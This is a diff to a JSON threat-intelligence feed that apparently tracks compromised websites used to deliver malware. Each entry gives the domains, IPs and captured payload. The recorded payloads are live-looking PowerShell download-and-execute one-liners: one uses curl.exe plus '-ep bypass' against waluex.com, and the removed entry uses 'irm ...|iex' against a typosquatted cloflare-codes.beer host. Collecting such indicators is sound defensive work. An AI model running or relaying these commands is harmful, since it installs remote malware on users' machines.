@@ -1,5 +1,26 @@
 [
   {
+    "UrlDomain": "lauramarrone.ar",
+    "DeliveryUrl": [
+      "sentrydb.org",
+      "waluex.com"
+    ],
+    "PayloadUrl": [
+      "https://waluex.com/zvjliP0",
+      "https://platform.twitter.com/jot.html"
+    ],
+    "IP": [
+      "144.217.61.179"
+    ],
+    "Related": [],
+    "Payload": "powershell -nop -c \"$fl=$env:TEMP+'\\mn.ps1'; powershell curl.exe -sk -o $fl 'https://waluex[.]com/zvjliP0';powershell -ep bypass -File $fl\"",
+    "ResolvedDownloadUrl": [
+      "https://waluex.com/zvjliP0"
+    ],
+    "ReportId": "cmxmg7sun040s0omlry7stkty",
+    "ScannedAt": "2026-12-13T23:02:00.700000+00:00"
+  },
+  {
     "UrlDomain": "sureshot.com.au",
     "DeliveryUrl": [
       "api-com.cfd"
@@ -394,24 +415,5 @@
     ],
     "ReportId": "cmxjq2lz506vk0omlgyng8jch",
     "ScannedAt": "2026-12-12T01:14:36.172000+00:00"
-  },
-  {
-    "UrlDomain": "www.goochfamily.org",
-    "DeliveryUrl": [
-      "cloflare-codes.beer"
-    ],
-    "PayloadUrl": [
-      "https://cloflare-codes.beer/eab7e6ee690ac634"
-    ],
-    "IP": [
-      "195.201.179.80"
-    ],
-    "Related": [],
-    "Payload": "irm 'cloflare-codes.beer/eab7e6ee690ac634'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://cloflare-codes.beer/eab7e6ee690ac634"
-    ],
-    "ReportId": "cmxjlqmb806mz0omljuod1xy7",
-    "ScannedAt": "2026-12-11T23:13:18.182000+00:00"
   }
 ]
